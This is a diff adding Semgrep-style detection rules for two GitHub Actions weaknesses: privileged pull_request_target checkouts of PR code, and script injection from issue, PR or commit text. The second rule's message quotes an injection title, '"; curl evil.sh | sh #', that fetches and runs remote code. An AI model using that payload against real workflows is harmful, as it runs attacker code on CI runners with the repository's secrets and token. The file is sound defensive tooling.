@@ -1,0 +1,78 @@
+# GitHub Actions workflow weaknesses. Written from scratch for 8200 Academy.
+rules:
+  - id: 8200.yaml.github-actions-pull-request-target-checkout
+    message: >-
+      This workflow runs on `pull_request_target` and checks out the pull
+      request's own code (`ref` set to the PR head). `pull_request_target`
+      runs with the base repository's secrets and a write-capable token,
+      so any later step that builds, installs or tests the checked-out code
+      runs an outside contributor's code with those privileges: anyone who
+      can open a pull request can steal the secrets or push to the
+      repository. Use the plain `pull_request` trigger for building
+      untrusted code, or do not check out the PR head in a privileged
+      workflow.
+    severity: ERROR
+    languages: [yaml]
+    paths:
+      include:
+        - "*.yml"
+        - "*.yaml"
+    metadata:
+      cwe: "CWE-829: Inclusion of Functionality from Untrusted Control Sphere"
+      owasp: "A08:2021 - Software and Data Integrity Failures"
+      confidence: high
+      category: security
+    patterns:
+      - pattern-either:
+          - pattern-inside: |
+              on: pull_request_target
+              ...
+          - pattern-inside: |
+              on: [..., pull_request_target, ...]
+              ...
+          - pattern-inside: |
+              on:
+                ...
+                pull_request_target: $TRIGGER
+                ...
+              ...
+      - pattern-inside: |
+          uses: "$ACTION"
+          ...
+      - metavariable-regex:
+          metavariable: $ACTION
+          regex: ^actions/checkout(?:@.*)?$
+      - pattern: "ref: $REF"
+      - metavariable-regex:
+          metavariable: $REF
+          regex: .*(?:github\.event\.pull_request\.head\.(?:sha|ref)|github\.head_ref|refs/pull/|github\.event\.number)
+
+  - id: 8200.yaml.github-actions-script-injection
+    message: >-
+      Attacker-controlled event text (issue or PR title/body, comment,
+      branch name, commit message) is inserted into a `run:` script or
+      `github-script` with `${{ ... }}`. The expression is pasted into the
+      script before it runs, so a title such as `"; curl evil.sh | sh #`
+      executes commands on the runner with the job's secrets and token.
+      Pass the value through an environment variable instead
+      (`env: TITLE: ${{ github.event.issue.title }}` and use `"$TITLE"` in
+      the script).
+    severity: ERROR
+    languages: [yaml]
+    paths:
+      include:
+        - "*.yml"
+        - "*.yaml"
+    metadata:
+      cwe: "CWE-78: OS Command Injection"
+      owasp: "A03:2021 - Injection"
+      confidence: high
+      category: security
+    patterns:
+      - pattern-inside: "steps: [...]"
+      - pattern-either:
+          - pattern: "run: $SCRIPT"
+          - pattern: "script: $SCRIPT"
+      - metavariable-regex:
+          metavariable: $SCRIPT
+          regex: (?s).*\$\{\{\s*(?:github\.event\.(?:issue\.(?:title|body)|pull_request\.(?:title|body|head\.ref|head\.label|head\.repo\.default_branch)|comment\.body|review\.body|review_comment\.body|discussion\.(?:title|body)|head_commit\.(?:message|author\.(?:name|email))|commits\[?[^}]*\.(?:message|name|email)|pages[^}]*\.page_name|workflow_run\.(?:head_branch|head_commit\.message|display_title))|github\.head_ref)\b
